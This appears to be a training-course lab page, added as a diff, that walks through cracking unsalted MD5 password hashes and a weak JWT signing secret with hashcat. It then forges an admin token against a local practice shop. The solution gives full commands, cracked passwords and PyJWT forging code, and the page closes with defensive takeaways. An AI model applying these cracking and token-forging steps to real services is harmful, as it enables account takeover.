@@ -1,0 +1,108 @@
+---
+title: "Lab 4: Cryptographic failures"
+kind: lab
+difficulty: intermediate
+minutes: 45
+sidebar:
+  order: 104
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Reuse the Acme Lab Shop container. You will need [hashcat](/tools-hub/hashcat/), and the wordlist at `labs/04-web-attacks/attacker/lab-04/wordlist.txt`. You already have the `.env` file's contents from Lab 3, which included `JWT_SECRET=acme2024`. For this lab, pretend you have **not** seen that, and recover the same secret the hard way, by cracking it.
+
+## Objective
+
+Crack all three accounts' password hashes, then crack the shop's JWT signing secret directly from a real token, and use the recovered secret to forge a token for an account you were never given credentials for.
+
+## Walkthrough
+
+1. The database stores `password_md5`, an unsalted MD5 hash of each account's password (you can see this by reading `seed.py`, or by SQL-injecting the column in Lab 5). Given the three hashes below, crack them with hashcat and the chapter's wordlist.
+
+   ```text
+   alice: 0571749e2ac330a7455809c6b0e7af90
+   bob:   8a24367a1f46c141048752f2d5bbd14b
+   admin: d4bda60d8d790aa9cde7a92177bd0bc6
+   ```
+
+2. Log in as alice normally and capture the `token` cookie you are issued. It is a JWT: three base64url parts separated by dots.
+3. Decode the token's header and payload (no secret needed for this part) and read what claims it carries.
+4. The signature is the part that actually needs the secret. Use `hashcat`'s JWT mode (`-m 16500`) to try to recover it. A pure dictionary attack against a short, non-dictionary-word secret like this one is unlikely to land by luck, so instead use what you already know about this fictional company: its name is "Acme Lab," and plenty of organizations append a year to a company name for exactly this kind of internal secret. Try a **mask** attack: the literal text `acme` followed by four digits.
+5. Once you have the secret, use it to sign your own token locally, claiming to be `admin` with `role: admin`, and use it as your cookie against `/admin`.
+
+## Hints
+
+<Hint n={1}>hashcat mode `0` is raw MD5. One hash per line in the input file.</Hint>
+<Hint n={2}>A JWT's three parts are base64url, not base64; `-` and `_` replace `+` and `/`, and padding is stripped.</Hint>
+<Hint n={3}>hashcat's mask syntax uses `?d` for a digit, `?l` for a lowercase letter. `"acme?d?d?d?d"` tries `acme0000` through `acme9999`.</Hint>
+<Hint n={4}>PyJWT's `jwt.encode(payload, secret, algorithm="HS256")` is enough to forge a new, validly-signed token once you have the secret.</Hint>
+
+## Solution
+
+<Solution>
+
+**Cracking the passwords:**
+
+```bash
+hashcat -m 0 -a 0 hashes.txt wordlist.txt --force
+```
+
+```text
+0571749e2ac330a7455809c6b0e7af90:sunshine
+8a24367a1f46c141048752f2d5bbd14b:P@ssw0rd!
+d4bda60d8d790aa9cde7a92177bd0bc6:correct-horse-battery-staple
+```
+
+All three fall in well under a minute, because unsalted MD5 is fast to compute and the passwords themselves were in the wordlist. Notably, even the admin account's much longer, genuinely decent passphrase cracks just as easily as the others **in this lab**, only because it happened to be in the exact wordlist tried; a wordlist without that specific phrase would not have found it, which is the real-world difference a long, non-dictionary passphrase makes. Check your own candidates in the [Password strength checker](/tools-hub/password-strength/): `sunshine` scores "Very weak" (a common password outright), `P@ssw0rd!` scores "Fair" despite its symbols, and `correct-horse-battery-staple` scores "Very strong" on length alone.
+
+**Cracking the JWT secret:**
+
+```bash
+curl -s -c alice.jar -d 'username=alice&password=sunshine' http://127.0.0.1:5001/login -o /dev/null
+grep token alice.jar | awk '{print $7}' > jwt.txt
+hashcat -m 16500 -a 3 jwt.txt "acme?d?d?d?d" --force
+```
+
+```text
+Guess.Mask.......: acme?d?d?d?d [8]
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+```
+
+The cracked-output file shows the recovered secret: `acme2024`. A keyspace of only 10,000 candidates (four digits) found it in a couple of seconds, precisely because the secret follows a guessable "company name plus year" pattern instead of being long and random.
+
+**Forging an admin token:**
+
+```python
+import jwt
+print(jwt.encode({"uid": 3, "username": "admin", "role": "admin"}, "acme2024", algorithm="HS256"))
+```
+
+```bash
+curl -s -b "token=<the forged token>" http://127.0.0.1:5001/admin
+```
+
+The admin page loads in full, listing every account, even though this token was never issued by the server. It was signed locally, by you, using the secret you cracked. Because `/admin`'s access check (from Lab 1) only verifies the token's signature and reads the `role` claim from inside it, a validly-signed token is indistinguishable from a real login, no matter who actually produced it.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Hash passwords with Argon2id or bcrypt. Both are deliberately slow and automatically salted, which defeats exactly the attack just performed.
+- Generate signing secrets with a cryptographically secure random generator, at least 256 bits for HS256, never a short human-chosen string.
+- Keep secrets out of source control and out of files that can end up in a web root; use a secrets manager or securely-injected environment configuration instead.
+- Rotate a secret immediately if there is any chance it has been exposed, which invalidates every token signed with it, including forged ones.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
